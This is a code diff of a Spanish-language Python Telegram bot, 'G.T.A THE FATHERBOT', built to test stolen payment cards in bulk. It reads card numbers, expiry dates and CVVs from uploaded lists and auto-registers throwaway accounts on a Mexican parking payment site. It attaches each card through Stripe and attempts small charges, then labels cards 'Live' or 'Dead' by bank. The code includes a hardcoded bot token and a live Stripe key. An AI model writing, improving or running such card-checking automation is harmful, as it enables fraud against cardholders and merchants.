@@ -17,15 +17,11 @@ BOT_TOKEN = os.getenv(
     "BOT_TOKEN", "8683769348:AAHfqc_ZRJj_tfALTGt3uMBDoiZeuoYK-OY"
 ).strip()
 DOMAIN = "https://park.inde.com.mx"
-STRIPE_PK = os.getenv(
-    "STRIPE_PK",
-    "pk_live_51RHyHUG8QJFMX2nwSlgBFRkQqgq3L4nESnN8TnPkhZFxdfo1zCPkzTCk7JYQE9qEW2xkBnaq3e7CaHNTOsHL9QhB00RTlU6Kpr",
-).strip()
 INERTIA_VERSION = os.getenv(
     "INERTIA_VERSION", "10635f61390c60da2f5d7fbf3a987f84"
 )
-MAX_WORKERS = 5
-POOL_SIZE = 10
+MAX_WORKERS = 1
+POOL_SIZE = 5
 
 logging.basicConfig(
     level=logging.INFO, format="%(asctime)s - %(levelname)s - %(message)s"
@@ -142,12 +138,7 @@ class ParkINDEMassBot:
         soup = BeautifulSoup(
             html_bytes.decode("utf-8", errors="ignore"), "html.parser"
         )
-        for name_attr in (
-            "csrf-token",
-            "_csrfToken",
-            "csrf_token",
-            "_token",
-        ):
+        for name_attr in ("csrf-token", "_csrfToken", "csrf_token", "_token"):
             meta = soup.find("meta", {"name": name_attr})
             if meta and meta.get("content"):
                 return meta["content"]
@@ -155,43 +146,6 @@ class ParkINDEMassBot:
             if inp and inp.get("value"):
                 return inp["value"]
         return ""
-
-    def _refrescar_csrf(self, sesion, url, limpiar_cookies=False):
-        if limpiar_cookies:
-            sesion.cookies.clear()
-        resp = sesion.get(url, timeout=15)
-        xsrf = self._get_xsrf_token(sesion)
-        csrf_html = self._extract_csrf_fallback(resp.content)
-        token_header = xsrf or csrf_html
-        return token_header, csrf_html, resp
-
-    def _build_laravel_headers(
-        self,
-        sesion,
-        token_override=None,
-        csrf_html=None,
-        referer=f"{DOMAIN}/balance",
-        inertia=False,
-        accept_json=False,
-    ):
-        xsrf = token_override or self._get_xsrf_token(sesion)
-        headers = {
-            "Accept": (
-                "application/json, text/plain, */*"
-                if accept_json
-                else "text/html, application/xhtml+xml"
-            ),
-            "X-Requested-With": "XMLHttpRequest",
-            "Referer": referer,
-        }
-        if xsrf:
-            headers["X-XSRF-TOKEN"] = xsrf
-        if csrf_html:
-            headers["X-CSRF-TOKEN"] = csrf_html
-        if inertia:
-            headers["X-Inertia"] = "true"
-            headers["X-Inertia-Version"] = INERTIA_VERSION
-        return headers
 
     def _limpiar_mensaje_respuesta(self, texto_raw, status_code=None):
         limpio = re.sub(r"\s+", " ", str(texto_raw or "")).strip()
@@ -214,84 +168,30 @@ class ParkINDEMassBot:
         if match_msg:
             return match_msg.group(1).strip()
         if "<html" in bajo or "<!doctype html" in bajo:
-            match_title = re.search(
-                r"<title[^>]*>(.*?)</title>", limpio, re.I
-            )
+            match_title = re.search(r"<title[^>]*>(.*?)</title>", limpio, re.I)
             if match_title:
                 return f"Respuesta HTML: {match_title.group(1).strip()}"
             return f"Respuesta HTML inesperada (HTTP {status_code or 's/c'})."
         return limpio[:150]
 
-    def _crear_stripe_payment_method(self, carta, mes, ano, cvv, holder_name):
-        num_limpio = re.sub(r"\D", "", str(carta or ""))
-        mes_limpio = str(mes or "").strip().lstrip("0") or "1"
-        ano_str = str(ano or "").strip()
-        if len(ano_str) == 2:
-            ano_limpio = "20" + ano_str
-        else:
-            ano_limpio = ano_str
-        cvc_limpio = str(cvv or "").strip()
-
-        form_data = {
-            "type": "card",
-            "card[number]": num_limpio,
-            "card[exp_month]": mes_limpio,
-            "card[exp_year]": ano_limpio,
-            "card[cvc]": cvc_limpio,
-            "billing_details[name]": holder_name,
-            "key": STRIPE_PK,
-        }
-        headers_stripe = {
-            "Origin": DOMAIN,
-            "Referer": f"{DOMAIN}/",
-            "User-Agent": (
-                "Mozilla/5.0 (Android 14; Mobile; rv:164.0) "
-                "Gecko/164.0 Firefox/164.0"
-            ),
-        }
-
-        resp = requests.post(
-            "https://api.stripe.com/v1/payment_methods",
-            data=form_data,
-            headers=headers_stripe,
-            timeout=20,
-        )
-        try:
-            data_json = resp.json()
-        except Exception:
-            data_json = {}
-
-        if (
-            resp.status_code == 200
-            and isinstance(data_json, dict)
-            and data_json.get("id")
-        ):
-            return True, data_json["id"], "Stripe PM creado."
-
-        err_msg = "Error al crear Stripe PaymentMethod."
-        if isinstance(data_json, dict) and isinstance(
-            data_json.get("error"), dict
-        ):
-            err_msg = (
-                data_json["error"].get("message")
-                or data_json["error"].get("code")
-                or err_msg
-            )
-        return False, None, f"{err_msg} (HTTP {resp.status_code})"
-
     def _registrar_cuenta_gen(self, sesion):
-        token_header, csrf_html, _ = self._refrescar_csrf(
-            sesion, f"{DOMAIN}/register", limpiar_cookies=True
-        )
-        reg_headers = self._build_laravel_headers(
-            sesion,
-            token_override=token_header,
-            csrf_html=csrf_html,
-            referer=f"{DOMAIN}/register",
-            inertia=True,
-            accept_json=False,
-        )
-        reg_headers["Content-Type"] = "application/json"
+        sesion.cookies.clear()
+        resp_reg_page = sesion.get(f"{DOMAIN}/register", timeout=15)
+        csrf_html = self._extract_csrf_fallback(resp_reg_page.content)
+        xsrf_token = self._get_xsrf_token(sesion) or csrf_html
+
+        reg_headers = {
+            "Accept": "application/json, text/plain, */*",
+            "Content-Type": "application/json",
+            "X-Requested-With": "XMLHttpRequest",
+            "X-Inertia": "true",
+            "X-Inertia-Version": INERTIA_VERSION,
+            "Referer": f"{DOMAIN}/register",
+        }
+        if xsrf_token:
+            reg_headers["X-XSRF-TOKEN"] = xsrf_token
+        if csrf_html:
+            reg_headers["X-CSRF-TOKEN"] = csrf_html
 
         datos_gen = self._gen_random_data()
         payload_reg = {
@@ -312,11 +212,10 @@ class ParkINDEMassBot:
             allow_redirects=True,
         )
         logger.info(
-            "POST /register (%s) -> status=%s url=%s body=%s",
+            "POST /register (%s) -> status=%s url=%s",
             datos_gen["email"],
             r_reg.status_code,
             r_reg.url,
-            r_reg.text[:140].replace("\n", " "),
         )
         if (
             r_reg.status_code >= 400
@@ -326,93 +225,10 @@ class ParkINDEMassBot:
             return (
                 False,
                 self._limpiar_mensaje_respuesta(r_reg.text, r_reg.status_code),
-                datos_gen["name"],
             )
-        return True, "", datos_gen["name"]
+        return True, ""
 
-    def _obtener_wallet_id(self, sesion, referer=f"{DOMAIN}/balance"):
-        wallet_id = None
-        token_header, csrf_html, _ = self._refrescar_csrf(sesion, referer)
-        r_wallet = sesion.get(
-            f"{DOMAIN}/api/wallet",
-            headers=self._build_laravel_headers(
-                sesion,
-                token_override=token_header,
-                csrf_html=csrf_html,
-                referer=referer,
-                accept_json=True,
-            ),
-            timeout=15,
-        )
-        logger.info(
-            "GET /api/wallet -> status=%s body=%s",
-            r_wallet.status_code,
-            r_wallet.text[:140].replace("\n", " "),
-        )
-        if r_wallet.status_code == 200:
-            try:
-                w_json = r_wallet.json()
-                if isinstance(w_json, dict):
-                    wallet_id = w_json.get("id") or (
-                        w_json.get("data", {}).get("id")
-                        if isinstance(w_json.get("data"), dict)
-                        else None
-                    )
-            except Exception:
-                pass
-        return wallet_id
-
-    def _asociar_tarjeta_stripe(self, sesion, carta, mes, ano, cvv, holder_name):
-        token_header, csrf_html, _ = self._refrescar_csrf(
-            sesion, f"{DOMAIN}/payment-method/create"
-        )
-        ok_pm, payment_method_id, msg_pm = self._crear_stripe_payment_method(
-            carta, mes, ano, cvv, holder_name
-        )
-        if not ok_pm or not payment_method_id:
-            return False, None, msg_pm
-
-        xsrf_actual = self._get_xsrf_token(sesion) or token_header
-        headers_pm = self._build_laravel_headers(
-            sesion,
-            token_override=xsrf_actual,
-            csrf_html=csrf_html,
-            referer=f"{DOMAIN}/payment-method/create",
-            inertia=True,
-            accept_json=False,
-        )
-        headers_pm["Content-Type"] = "application/json"
-        payload_pm = {
-            "payment_method_id": payment_method_id,
-            "default_payment_method": False,
-        }
-        if csrf_html:
-            payload_pm["_token"] = csrf_html
-
-        r_assoc = sesion.post(
-            f"{DOMAIN}/payment-method",
-            json=payload_pm,
-            headers=headers_pm,
-            timeout=15,
-        )
-        logger.info(
-            "POST /payment-method -> status=%s body=%s",
-            r_assoc.status_code,
-            r_assoc.text[:160].replace("\n", " "),
-        )
-        if r_assoc.status_code >= 400:
-            return (
-                False,
-                payment_method_id,
-                self._limpiar_mensaje_respuesta(
-                    r_assoc.text, r_assoc.status_code
-                ),
-            )
-        return True, payment_method_id, f"Asociada ({payment_method_id})."
-
-    def charge_card_via_web_flow(
-        self, carta, mes, ano, cvv, importe=50, modo="charge"
-    ):
+    def charge_card_via_web_flow(self, carta, mes, ano, cvv, importe=50):
         acct = self._next_acct()
         banco = detectar_banco_por_bin(carta)
         ult4 = carta[-4:] if len(carta) >= 4 else "?"
@@ -422,135 +238,123 @@ class ParkINDEMassBot:
         if not acct:
             return {
                 "estado_oper": "failed",
-                "tipo_resultado": "DECLINED",
                 "mensaje_servicio": "Sin sesión disponible",
                 "tiempo_real_duran": "00.00",
                 "tarjetacuatro": ult4,
                 "monto": monto_objetivo,
-                "modo": modo,
                 "banco": banco,
             }
 
         sesion = acct["sesion"]
         ini_tiempo = time.time()
         status = "failed"
-        tipo_resultado = "DECLINED"
         rep_msg = ""
 
         try:
-            registrado, err_reg, holder_name = self._registrar_cuenta_gen(sesion)
+            registrado, err_reg = self._registrar_cuenta_gen(sesion)
             if not registrado:
                 reset_sesion = True
                 status = "failed"
-                tipo_resultado = "DECLINED"
                 rep_msg = (
                     f"Falló registro gen: {err_reg}"
                     if err_reg
                     else "Falló el registro automático de cuenta."
                 )
             else:
-                asociada, payment_method_id, msg_asoc = (
-                    self._asociar_tarjeta_stripe(
-                        sesion, carta, mes, ano, cvv, holder_name
-                    )
+                sesion.get(f"{DOMAIN}/payment-method/create", timeout=15)
+                xsrf_actual = self._get_xsrf_token(sesion)
+                headers_pm = {
+                    "Accept": "application/json, text/plain, */*",
+                    "X-Requested-With": "XMLHttpRequest",
+                    "Referer": f"{DOMAIN}/payment-method/create",
+                }
+                if xsrf_actual:
+                    headers_pm["X-XSRF-TOKEN"] = xsrf_actual
+
+                r_pm = sesion.get(
+                    f"{DOMAIN}/payment-methods", headers=headers_pm, timeout=15
                 )
+                payment_method_id = None
+                if r_pm.status_code == 200:
+                    try:
+                        pm_json = r_pm.json()
+                        pm_list = (
+                            pm_json.get("data", [])
+                            if isinstance(pm_json, dict)
+                            else []
+                        )
+                        if pm_list:
+                            payment_method_id = pm_list[0].get("id")
+                    except Exception:
+                        payment_method_id = None
 
-                if not asociada:
+                if not payment_method_id:
                     status = "failed"
-                    tipo_resultado = "DECLINED"
-                    rep_msg = msg_asoc
-                elif modo == "auth" or monto_objetivo == 0:
-                    status = "auth_live"
-                    tipo_resultado = "LIVE AUTH"
-                    rep_msg = f"LIVE AUTH / FONDOS · {msg_asoc}"
+                    rep_msg = (
+                        "Falta método de pago asociado (Stripe Elements "
+                        "requiere navegador real para generar pm_...)."
+                    )
+                elif monto_objetivo == 0:
+                    status = "success"
+                    rep_msg = f"TARJETA ASOCIADA ({payment_method_id})"
                 else:
-                    token_balance, csrf_balance, _ = self._refrescar_csrf(
-                        sesion, f"{DOMAIN}/balance"
-                    )
-                    wallet_id = self._obtener_wallet_id(
-                        sesion, referer=f"{DOMAIN}/balance"
-                    )
-                    xsrf_final = (
-                        self._get_xsrf_token(sesion) or token_balance
-                    )
+                    r_bal_page = sesion.get(f"{DOMAIN}/balance", timeout=15)
+                    csrf_bal = self._get_xsrf_token(
+                        sesion
+                    ) or self._extract_csrf_fallback(r_bal_page.content)
+                    headers_bal = {
+                        "Accept": "text/html, application/xhtml+xml",
+                        "Content-Type": "application/json",
+                        "X-Requested-With": "XMLHttpRequest",
+                        "X-Inertia": "true",
+                        "X-Inertia-Version": INERTIA_VERSION,
+                        "Referer": f"{DOMAIN}/balance",
+                    }
+                    if csrf_bal:
+                        headers_bal["X-XSRF-TOKEN"] = csrf_bal
 
-                    payload_cargo = {
+                    body_cargo = {
                         "amount": monto_objetivo,
                         "payment_method_id": payment_method_id,
                     }
-                    if wallet_id is not None:
-                        payload_cargo["wallet_id"] = wallet_id
-                    if csrf_balance:
-                        payload_cargo["_token"] = csrf_balance
-
-                    headers_cargo = self._build_laravel_headers(
-                        sesion,
-                        token_override=xsrf_final,
-                        csrf_html=csrf_balance,
-                        referer=f"{DOMAIN}/balance",
-                        inertia=True,
-                    )
-                    headers_cargo["Content-Type"] = "application/json"
-
                     r_resul = sesion.post(
                         f"{DOMAIN}/balance",
-                        json=payload_cargo,
-                        headers=headers_cargo,
+                        json=body_cargo,
+                        headers=headers_bal,
                         timeout=15,
                     )
-                    logger.info(
-                        "POST /balance -> status=%s body=%s",
-                        r_resul.status_code,
-                        r_resul.text[:160].replace("\n", " "),
-                    )
-
-                    texto_limpio = self._limpiar_mensaje_respuesta(
-                        r_resul.text, r_resul.status_code
-                    )
-
+                    bajo = r_resul.text.lower()
                     if r_resul.status_code == 200 and (
-                        "exitoso" in r_resul.text.lower()
-                        or "confirma" in r_resul.text.lower()
-                        or "success" in r_resul.text.lower()
+                        "exitoso" in bajo
+                        or "confirma" in bajo
+                        or "success" in bajo
                     ):
-                        status = "charged_live"
-                        tipo_resultado = "LIVE CHARGED"
-                        rep_msg = "LIVE CHARGED · Pago confirmado por sistema."
+                        status = "success"
+                        rep_msg = "Pago confirmado por sistema."
                     else:
-                        status = "auth_live"
-                        tipo_resultado = "LIVE AUTH"
-                        detalle_recarga = (
-                            texto_limpio
-                            if texto_limpio
-                            else "Recarga no completada"
-                        )
-                        rep_msg = (
-                            f"LIVE AUTH / FONDOS (sin recarga: {detalle_recarga})"
+                        status = "failed"
+                        rep_msg = self._limpiar_mensaje_respuesta(
+                            r_resul.text, r_resul.status_code
                         )
 
         except Exception as exep:
             reset_sesion = True
             status = "failed"
-            tipo_resultado = "DECLINED"
-            base_msg = rep_msg if rep_msg else str(exep)
-            rep_msg = f"{base_msg}, falló el escaneo."
+            rep_msg = f"{rep_msg or str(exep)}, falló el escaneo."
         finally:
             self._release_acct(acct, reset_session=reset_sesion)
 
         duracion_segundos = f"{time.time() - ini_tiempo:05.2f}"
-
         return {
             "estado_oper": status,
-            "tipo_resultado": tipo_resultado,
             "mensaje_servicio": rep_msg,
             "tiempo_real_duran": duracion_segundos,
             "tarjetacuatro": ult4,
             "monto": monto_objetivo,
-            "modo": modo,
             "banco": banco,
         }
 
-    def proc_arch(self, txt_cuerpo_raw, amount, modo="charge"):
+    def proc_arch(self, txt_cuerpo_raw, amount):
         ls_respuestas = []
         lista_cartas = (txt_cuerpo_raw or "").strip().splitlines()
         fvs_mapa = {}
@@ -560,7 +364,6 @@ class ParkINDEMassBot:
                 fParts = linea.split("|") if "|" in linea else linea.split(",")
                 if len(fParts) < 4:
                     continue
-
                 fc_num, fme, larye, cvc = [p.strip() for p in fParts[:4]]
                 lCobrado = exec_pool.submit(
                     self.charge_card_via_web_flow,
@@ -569,7 +372,6 @@ class ParkINDEMassBot:
                     larye,
                     cvc,
                     amount,
-                    modo,
                 )
                 fvs_mapa[lCobrado] = linea
 
@@ -585,41 +387,26 @@ class ParkINDEMassBot:
 ######################################################################
 ################## LÓGICA EXTERNA PARA TELEGRAM ####################
 
+app_telebot = telebot.TeleBot(BOT_TOKEN)
+gestor_instancias_parking = ParkINDEMassBot(pool_size=POOL_SIZE)
 user_selected_action = {}
-gestor_instancias_parking = None
-
-
-def obtener_gestor():
-    global gestor_instancias_parking
-    if gestor_instancias_parking is None:
-        gestor_instancias_parking = ParkINDEMassBot()
-    return gestor_instancias_parking
 
 
 def construir_salida_grafica(detalles_generales, etiqueta_origen):
-    estado = detalles_generales.get("estado_oper")
-    modo = detalles_generales.get("modo", "charge")
-
-    if estado == "charged_live":
+    estado = detalles_generales.get("estado_oper", "failed")
+    if estado == "success":
         emoji = "🟢"
-        status_text = "LIVE CHARGED"
-        estado_label = "LIVE CHARGED"
-    elif estado == "auth_live":
-        emoji = "🟡"
-        status_text = "LIVE AUTH / FONDOS"
-        estado_label = "LIVE AUTH / FONDOS"
-    else:
+        status_text = "CHARGED SUCCESS"
+    elif estado == "failed":
         emoji = "🔴"
-        status_text = "AUTH FAILED" if modo == "auth" else "CHARGED FAILED"
-        estado_label = "DECLINED"
+        status_text = "CHARGED FAILED"
+    else:
+        emoji = "🟡"
+        status_text = "PENDING"
 
     mensaje_op = detalles_generales.get("mensaje_servicio", "").replace('"', "")
     tiempo = detalles_generales.get("tiempo_real_duran", "00.00")
-    importe_txt = (
-        "AUTH (sin cargo)"
-        if modo == "auth"
-        else f"${detalles_generales.get('monto', 50)} MXN"
-    )
+    monto = detalles_generales.get("monto", 50)
     banco = detalles_generales.get("banco") or detectar_banco_por_bin(
         etiqueta_origen
     )
@@ -628,131 +415,100 @@ def construir_salida_grafica(detalles_generales, etiqueta_origen):
 ━━━━━━━━━━━━━━━━━━━━━━
 
 💳 Tarjeta: {etiqueta_origen}
-💰 Importe: {importe_txt}
+💰 Importe: ${monto} MXN
 🏦 Banco: {banco}
 🌐 Gateway: INDE
 ⏰ Tiempo: {tiempo} s
-📡 Estado: {estado_label}
+📡 Estado: {estado.upper()}
 📇 Respuesta: {mensaje_op}
 
 ━━━━━━━━━━━━━━━━━━━━━━
    🗯 G.T.A THE FATHERBOT 🗯"""
 
 
-def registrar_handlers(app_telebot):
-    @app_telebot.message_handler(commands=["start"])
-    def saludarInicio(message):
-        markup = telebot.types.ReplyKeyboardMarkup(
-            resize_keyboard=True, row_width=2
-        )
-        btn_auth = telebot.types.KeyboardButton("🔑 AUTH (Asociar)")
-        btn_20 = telebot.types.KeyboardButton("💰 $20 MXN")
-        btn_50 = telebot.types.KeyboardButton("💰 $50 MXN")
-        btn_100 = telebot.types.KeyboardButton("💰 $100 MXN")
-        btn_200 = telebot.types.KeyboardButton("💰 $200 MXN")
-        markup.add(btn_auth, btn_20, btn_50, btn_100, btn_200)
-        app_telebot.reply_to(
-            message, "Selecciona una opción:", reply_markup=markup
-        )
-
-    @app_telebot.message_handler(commands=["reset"])
-    def resetearEstado(message):
-        user_selected_action.pop(message.chat.id, None)
-        gestor = obtener_gestor()
-        gestor._init_pool()
-        app_telebot.send_message(
-            message.chat.id, "Estado y pool de sesiones reiniciados."
-        )
-
-    @app_telebot.message_handler(
-        func=lambda msg: msg.text
-        and msg.text
-        in [
-            "🔑 AUTH (Asociar)",
-            "💰 $20 MXN",
-            "💰 $50 MXN",
-            "💰 $100 MXN",
-            "💰 $200 MXN",
-        ]
+@app_telebot.message_handler(commands=["start"])
+def saludarInicio(message):
+    markup = telebot.types.ReplyKeyboardMarkup(
+        resize_keyboard=True, row_width=2
     )
-    def handle_buttons(message):
-        action_map = {
-            "🔑 AUTH (Asociar)": ("auth", 0),
-            "💰 $20 MXN": ("charge", 20),
-            "💰 $50 MXN": ("charge", 50),
-            "💰 $100 MXN": ("charge", 100),
-            "💰 $200 MXN": ("charge", 200),
-        }
-        modo, selected_amount = action_map.get(message.text, ("charge", 50))
-        user_selected_action[message.chat.id] = (modo, selected_amount)
+    btn_auth = telebot.types.KeyboardButton("🔑 AUTH (Asociar)")
+    btn_20 = telebot.types.KeyboardButton("💰 $20 MXN")
+    btn_50 = telebot.types.KeyboardButton("💰 $50 MXN")
+    btn_100 = telebot.types.KeyboardButton("💰 $100 MXN")
+    btn_200 = telebot.types.KeyboardButton("💰 $200 MXN")
+    markup.add(btn_auth, btn_20, btn_50, btn_100, btn_200)
+    app_telebot.reply_to(
+        message, "Selecciona una opción:", reply_markup=markup
+    )
 
-        instruccion = (
-            "asociar (AUTH sin cargo)"
-            if modo == "auth"
-            else f"cargar ${selected_amount} MXN"
-        )
-        app_telebot.send_message(
-            message.chat.id,
-            f"Mándame el archivo .txt o el texto con las tarjetas para {instruccion}.",
-        )
 
-    def ejecutar_procesamiento(message, content, modo, amount):
-        etiqueta_proc = (
-            "AUTH (sin cargo)" if modo == "auth" else f"${amount} MXN"
-        )
-        lineas = [l for l in (content or "").splitlines() if l.strip()]
-        app_telebot.send_message(
-            message.chat.id,
-            f"Procesando {len(lineas)} tarjetas ({etiqueta_proc})... ⏳",
-        )
+@app_telebot.message_handler(
+    func=lambda msg: msg.text
+    and msg.text
+    in [
+        "🔑 AUTH (Asociar)",
+        "💰 $20 MXN",
+        "💰 $50 MXN",
+        "💰 $100 MXN",
+        "💰 $200 MXN",
+    ]
+)
+def handle_buttons(message):
+    amount_map = {
+        "🔑 AUTH (Asociar)": 0,
+        "💰 $20 MXN": 20,
+        "💰 $50 MXN": 50,
+        "💰 $100 MXN": 100,
+        "💰 $200 MXN": 200,
+    }
+    selected_amount = amount_map.get(message.text, 50)
+    user_selected_action[message.chat.id] = selected_amount
 
-        gestor = obtener_gestor()
-        resultados = gestor.proc_arch(content, amount, modo=modo)
+    app_telebot.send_message(
+        message.chat.id,
+        f"Mándame el archivo .txt o el texto con las tarjetas para {'asociar (AUTH)' if selected_amount == 0 else f'cargar ${selected_amount} MXN'}.",
+    )
 
-        live_charged = sum(
-            1 for r in resultados if r["estado_oper"] == "charged_live"
-        )
-        live_auth = sum(
-            1 for r in resultados if r["estado_oper"] == "auth_live"
-        )
-        live_total = live_charged + live_auth
-        dead_total = len(resultados) - live_total
 
-        for res in resultados:
-            output_text = construir_salida_grafica(res, res.get("origLine", ""))
-            app_telebot.send_message(message.chat.id, output_text)
+def process_cards(message, content, amount):
+    lineas = [l for l in (content or "").splitlines() if l.strip()]
+    app_telebot.send_message(
+        message.chat.id, f"Procesando {len(lineas)} tarjetas (1 worker)... ⏳"
+    )
 
-        app_telebot.send_message(
-            message.chat.id,
-            f"""📊 REPORTE FINAL · INDE · {etiqueta_proc}
-🟢 Charged: {live_charged} | 🟡 Auth/Fondos: {live_auth} | ❌ Dead: {dead_total} 👤 User: CERVANDO PRIORIDAD 1 C.D.P.S (CDPS009) 🗯 G.T.A THE FATHERBOT 🗯""",
-        )
+    resultados = gestor_instancias_parking.proc_arch(content, amount)
+    succ = sum(1 for r in resultados if r["estado_oper"] == "success")
 
-    @app_telebot.message_handler(func=lambda msg: msg.document is not None)
-    def handle_doc(message):
-        file_info = app_telebot.get_file(message.document.file_id)
-        downloaded_file = app_telebot.download_file(file_info.file_path)
-        content = downloaded_file.decode("utf-8", errors="ignore")
+    for res in resultados:
+        output_text = construir_salida_grafica(res, res.get("origLine", ""))
+        app_telebot.send_message(message.chat.id, output_text)
 
-        modo, amount = user_selected_action.pop(
-            message.chat.id, ("charge", 50)
-        )
-        ejecutar_procesamiento(message, content, modo, amount)
+    app_telebot.send_message(
+        message.chat.id,
+        f"""📊 REPORTE FINAL · INDE · CHARGED ${amount} MXN
+✅ Live: {succ} ❌ Dead: {len(resultados) - succ} 👤 User: CERVANDO PRIORIDAD 1 C.D.P.S (CDPS009) 🗯 G.T.A THE FATHERBOT 🗯""",
+    )
 
-    @app_telebot.message_handler(func=lambda msg: bool(msg.text))
-    def handle_text_cards(message):
-        if message.chat.id not in user_selected_action:
-            return
 
-        modo, amount = user_selected_action.pop(message.chat.id)
-        ejecutar_procesamiento(message, message.text, modo, amount)
+@app_telebot.message_handler(func=lambda msg: msg.document is not None)
+def handle_doc(message):
+    file_info = app_telebot.get_file(message.document.file_id)
+    downloaded_file = app_telebot.download_file(file_info.file_path)
+    content = downloaded_file.decode("utf-8", errors="ignore")
+
+    amount = user_selected_action.pop(message.chat.id, 50)
+    process_cards(message, content, amount)
+
+
+@app_telebot.message_handler(func=lambda msg: bool(msg.text))
+def handle_text_cards(message):
+    if message.chat.id not in user_selected_action:
+        return
+
+    amount = user_selected_action.pop(message.chat.id)
+    process_cards(message, message.text, amount)
 
 
 if __name__ == "__main__":
-    if not BOT_TOKEN:
-        raise RuntimeError("Falta BOT_TOKEN.")
-    logger.info("Iniciando bot de Telegram...")
-    app_telebot = telebot.TeleBot(BOT_TOKEN)
-    registrar_handlers(app_telebot)
     app_telebot.remove_webhook()
     app_telebot.polling(none_stop=True, interval=0, timeout=20)
